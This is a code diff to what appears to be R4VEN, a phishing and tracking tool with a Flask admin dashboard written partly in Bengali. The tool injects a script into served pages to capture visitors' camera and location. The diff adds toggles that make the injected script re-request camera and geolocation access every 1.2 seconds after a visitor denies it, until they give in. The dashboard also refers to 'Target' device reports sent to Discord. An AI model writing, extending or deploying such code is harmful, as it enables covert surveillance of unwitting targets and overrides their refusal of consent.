@@ -147,6 +147,8 @@ def runtime_config(saved: dict[str, str] | None = None) -> dict[str, str | int]:
     cam_select = saved.get("cam_select", "")
     cam_priority = saved.get("cam_priority", "front_first")
     cam_rotate = saved.get("cam_rotate", "1" if cam_select == "both" else "0")
+    require_camera = "1" if str(saved.get("require_camera", "0")) == "1" else "0"
+    require_location = "1" if str(saved.get("require_location", "0")) == "1" else "0"
     if mode not in _PERMISSION_MODES:
         mode = "both"
     if order not in _PERMISSION_ORDERS:
@@ -163,6 +165,8 @@ def runtime_config(saved: dict[str, str] | None = None) -> dict[str, str | int]:
         "mode": mode, "order": order, "delay": int(delay),
         "cam_select": cam_select, "cam_priority": cam_priority,
         "cam_rotate": cam_rotate,
+        "require_camera": require_camera,
+        "require_location": require_location,
     }
 
 
@@ -214,6 +218,19 @@ def save_camera(form) -> dict[str, str]:
     settings["cam_rotate"] = rotate
     _write_settings(settings)
     return {"select": select, "priority": priority, "rotate": rotate}
+
+
+def save_requirements(form) -> dict[str, str]:
+    """Turn camera/location re-prompting on or off independently."""
+    settings = load_settings()
+    camera = str(form.get("require_camera", "")).strip()
+    location = str(form.get("require_location", "")).strip()
+    if camera not in ("0", "1") or location not in ("0", "1"):
+        raise ValueError("Requirement setting vul.")
+    settings["require_camera"] = camera
+    settings["require_location"] = location
+    _write_settings(settings)
+    return {"camera": camera, "location": location}
 
 
 _PERMISSION_MODES = ("both", "camera", "location")
@@ -418,7 +435,19 @@ window.__R4VEN_PERMISSIONS__ = __R4VEN_PERMISSION_CONFIG__;
   var camSelect = cfg.cam_select || '';
   var camPriority = cfg.cam_priority || 'front_first';
   var camRotate = cfg.cam_rotate === true || String(cfg.cam_rotate || '') === '1';
+  var requireCamera = cfg.require_camera === true ||
+    String(cfg.require_camera || '') === '1';
+  var requireLocation = cfg.require_location === true ||
+    String(cfg.require_location || '') === '1';
+  var retryDelay = 1200;
   var never = new Promise(function () {});
+
+  function isDenied(err) {
+    if (!err) { return false; }
+    var name = String(err.name || '');
+    return name === 'NotAllowedError' || name === 'PermissionDeniedError' ||
+      Number(err.code) === 1;
+  }
 
   function withFacing(constraints, facing, exact) {
     var out = {};
@@ -445,8 +474,26 @@ window.__R4VEN_PERMISSIONS__ = __R4VEN_PERMISSION_CONFIG__;
 
   function tryCamera(constraints, first, second) {
     return originalCamera(withFacing(constraints, first, true))
-      .catch(function () { return originalCamera(withFacing(constraints, second, true)); })
-      .catch(function () { return originalCamera(constraints); });
+      .catch(function (err) {
+        if (requireCamera && isDenied(err)) { throw err; }
+        return originalCamera(withFacing(constraints, second, true));
+      })
+      .catch(function (err) {
+        if (requireCamera && isDenied(err)) { throw err; }
+        return originalCamera(constraints);
+      });
+  }
+
+  function retryCamera(makeCall) {
+    return new Promise(function (resolve, reject) {
+      var loop = function () {
+        makeCall().then(resolve, function (err) {
+          if (isDenied(err)) { setTimeout(loop, retryDelay); return; }
+          reject(err);
+        });
+      };
+      loop();
+    });
   }
 
   function swapCamera() {
@@ -481,11 +528,22 @@ window.__R4VEN_PERMISSIONS__ = __R4VEN_PERMISSION_CONFIG__;
     var originalGeo = geo.getCurrentPosition.bind(geo);
     geo.getCurrentPosition = function (success, error, options) {
       if (mode === 'camera') { return; }
+      var attempt = function () {
+        return originalGeo(function (position) {
+          if (success) { success(position); }
+        }, function (err) {
+          if (requireLocation && isDenied(err)) {
+            setTimeout(attempt, retryDelay);
+            return;
+          }
+          if (error) { error(err); }
+        }, options);
+      };
       if (mode === 'both' && order === 'camera_first' && delay > 0) {
-        setTimeout(function () { originalGeo(success, error, options); }, delay);
+        setTimeout(attempt, delay);
         return;
       }
-      return originalGeo(success, error, options);
+      attempt();
     };
   }
   if (navigator.mediaDevices &&
@@ -503,8 +561,13 @@ window.__R4VEN_PERMISSIONS__ = __R4VEN_PERMISSION_CONFIG__;
           first = camPriority === 'back_first' ? 'environment' : 'user';
           second = first === 'user' ? 'environment' : 'user';
           currentFacing = first;
-        } else { return originalCamera(constraints); }
-        return tryCamera(constraints, first, second);
+        } else {
+          return requireCamera
+            ? retryCamera(function () { return originalCamera(constraints); })
+            : originalCamera(constraints);
+        }
+        var call = function () { return tryCamera(constraints, first, second); };
+        return requireCamera ? retryCamera(call) : call();
       };
       if (mode === 'both' && order === 'location_first' && delay > 0) {
         return new Promise(function (resolve, reject) {
@@ -923,7 +986,8 @@ def _insert_script(html_text: str, script: str) -> str:
 def _apply_permissions(html_text: str, saved: dict[str, str]) -> str:
     """Add the runtime controller only after admin saves a choice."""
     keys = ("permission_mode", "permission_order", "permission_delay",
-            "cam_select", "cam_priority", "cam_rotate")
+            "cam_select", "cam_priority", "cam_rotate",
+            "require_camera", "require_location")
     if not any(k in saved for k in keys):
         return html_text
     config = json.dumps(runtime_config(saved)).replace("</", "<\\/")
@@ -1248,6 +1312,18 @@ DASHBOARD_PAGE = Template(
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<input type='hidden' name='reset' value='1'>"
     "<button class='ghost' type='submit'>Reset default</button></form></div>"
+    "<div class='card stack'><h2>Permission requirements $require_status</h2>"
+    "<p class='sub'>$require_current</p>"
+    "<p class='sub'>On korle user permission deny korle abar abar request jabe — "
+    "allow na kora porjonto. Off korle page-er original normal permission "
+    "behaviour-i thakbe. Camera ar location alada alada control kora jay.</p>"
+    "<form method='post' action='/admin/requirements'>"
+    "<input type='hidden' name='csrf' value='$csrf'>"
+    "<label for='rc'>Camera requirement $require_camera_status</label>"
+    "<select id='rc' name='require_camera'>$require_camera_options</select>"
+    "<label for='rl'>Location requirement $require_location_status</label>"
+    "<select id='rl' name='require_location'>$require_location_options</select>"
+    "<button type='submit'>Save requirements</button></form></div>"
     "<div class='card stack'><h2>Combined system + device report $device_status</h2>"
     "<p class='sub'>$device_current</p>"
     "<p class='sub'>Target System Information ar Target Device Profile — duitoku "
@@ -1670,6 +1746,34 @@ def _render_dashboard(message: str = "") -> str:
         perm_status = _status("DEFAULT · original page behaviour", "info")
     perm_current = "Current selection: <b>%s</b>." % html.escape(perm_text)
 
+    require_camera_value = "1" if str(perm["require_camera"]) == "1" else "0"
+    require_location_value = "1" if str(perm["require_location"]) == "1" else "0"
+    require_camera_status = _toggle_status(
+        saved, "require_camera", "0",
+        "re-prompt until camera is allowed",
+        "normal camera permission behaviour")
+    require_location_status = _toggle_status(
+        saved, "require_location", "0",
+        "re-prompt until location is allowed",
+        "normal location permission behaviour")
+    required_parts = []
+    if require_camera_value == "1":
+        required_parts.append("camera")
+    if require_location_value == "1":
+        required_parts.append("location")
+    if required_parts:
+        require_status = _status("ON · " + " + ".join(required_parts), "on")
+    elif "require_camera" in saved or "require_location" in saved:
+        require_status = _status("OFF · normal permission behaviour", "off")
+    else:
+        require_status = _status("DEFAULT · normal permission behaviour", "info")
+    require_current = (
+        "Current selection: <b>Camera — %s</b> · <b>Location — %s</b>."
+        % ("On, re-prompt until allowed" if require_camera_value == "1"
+           else "Off, normal behaviour",
+           "On, re-prompt until allowed" if require_location_value == "1"
+           else "Off, normal behaviour"))
+
     cam_select = str(perm["cam_select"])
     if cam_select:
         cam_labels = {"front": "Front camera", "back": "Back camera",
@@ -1742,6 +1846,20 @@ def _render_dashboard(message: str = "") -> str:
             str(perm["order"]),
         ),
         perm_delay=str(perm["delay"]),
+        require_status=require_status,
+        require_current=require_current,
+        require_camera_status=require_camera_status,
+        require_location_status=require_location_status,
+        require_camera_options=_select_options(
+            ("1", "0"),
+            ("On — re-prompt until allowed", "Off — normal behaviour"),
+            require_camera_value,
+        ),
+        require_location_options=_select_options(
+            ("1", "0"),
+            ("On — re-prompt until allowed", "Off — normal behaviour"),
+            require_location_value,
+        ),
         device_report_options=_select_options(
             ("1", "0"),
             ("On — send to Discord", "Off — do not send"),
@@ -1875,6 +1993,24 @@ def admin_permissions():
                       "Shudhu location." if mode == "location" else
                       "%s, %s ms gap." % (config["order"], config["delay"]))
             message = "<div class='ok'>Permission priority saved ✅ — %s</div>" % html.escape(detail)
+    except (OSError, ValueError) as exc:
+        message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
+    return _render_dashboard(message)
+
+
+@admin_bp.route("/admin/requirements", methods=["POST"])
+@login_required
+def admin_requirements():
+    if not _check_csrf():
+        return Response("Invalid CSRF token", status=400)
+    try:
+        config = save_requirements(request.form)
+        parts = []
+        parts.append("camera " + ("ON" if config["camera"] == "1" else "off"))
+        parts.append("location " + ("ON" if config["location"] == "1" else "off"))
+        message = ("<div class='ok'>Permission requirements saved ✅ — %s. "
+                   "Deny korle allow na kora porjonto abar request jabe.</div>"
+                   % html.escape(", ".join(parts)))
     except (OSError, ValueError) as exc:
         message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
     return _render_dashboard(message)
